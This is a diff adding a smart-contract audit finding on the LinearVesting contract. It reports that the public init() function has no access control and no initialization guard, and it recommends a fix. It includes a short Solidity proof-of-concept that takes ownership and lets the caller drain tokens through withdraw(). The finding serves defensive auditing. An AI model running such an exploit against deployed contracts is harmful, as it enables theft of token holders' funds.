@@ -1,0 +1,86 @@
+Based on my analysis of the `LinearVesting` contract, I've identified a critical access control vulnerability.
+
+## Access Control Issue Found
+
+### 1. Function `init()` - Missing Access Control / No Initialization Guard
+
+**Location:** `contracts/LinearVesting.sol` lines 73-79 (also in `MainContractFlattened.sol` lines ~170-176)
+
+```solidity
+function init(
+    IERC20 initToken,
+    uint256 initPeriods,
+    uint256 initInterval
+) public {
+    token = initToken;
+    periods = initPeriods;
+    interval = initInterval;
+    owner = _msgSender();
+}
+```
+
+**Reason:** The `init()` function is `public` with no access control modifier and no initialization guard. This creates two critical issues:
+
+1. **Front-running initialization:** Any external address can call `init()` before the legitimate deployer, setting themselves as the `owner` and controlling all owner-restricted functions (`setHandler`, `setSwitchOperator`, `withdraw`, `transferOwner`).
+
+2. **Re-initialization attack:** Even after the contract is properly initialized, there's no check to prevent `init()` from being called again. An attacker can call `init()` at any time to overwrite the `owner`, `token`, `periods`, and `interval` state variables, effectively taking full control of the contract.
+
+## Proof of Concept
+
+```solidity
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.0;
+
+import "./LinearVesting.sol";
+
+contract PoC {
+    LinearVesting public vesting;
+    IERC20 public attackToken;
+    
+    function attack(address _vestingAddress) external {
+        vesting = LinearVesting(_vestingAddress);
+        attackToken = IERC20(address(this)); // attacker's token
+        
+        // Attacker calls init() to become owner and set their token
+        vesting.init(attackToken, 100, 86400);
+        
+        // Now attacker is the owner and can:
+        // 1. Call withdraw() to drain any tokens in the contract
+        // 2. Call setHandler() to control handler functions
+        // 3. Call transferOwner() to maintain persistent control
+    }
+    
+    // Even if already initialized, attacker can re-initialize:
+    function attackReinit(address _vestingAddress) external {
+        vesting = LinearVesting(_vestingAddress);
+        
+        // Re-initialize to take over ownership
+        vesting.init(IERC20(address(0)), 0, 0);
+        
+        // Attacker is now the owner
+        // Can call withdraw() for any token in the contract
+    }
+}
+```
+
+**Recommended Fix:**
+1. Add an `initialized` flag to prevent re-initialization
+2. Use a constructor instead of an `init()` function, or add `onlyOwner` modifier after initial setup
+3. Add an initialization check at the start of `init()`:
+
+```solidity
+bool public initialized;
+
+function init(
+    IERC20 initToken,
+    uint256 initPeriods,
+    uint256 initInterval
+) public {
+    require(!initialized, "Already initialized");
+    initialized = true;
+    token = initToken;
+    periods = initPeriods;
+    interval = initInterval;
+    owner = _msgSender();
+}
+```
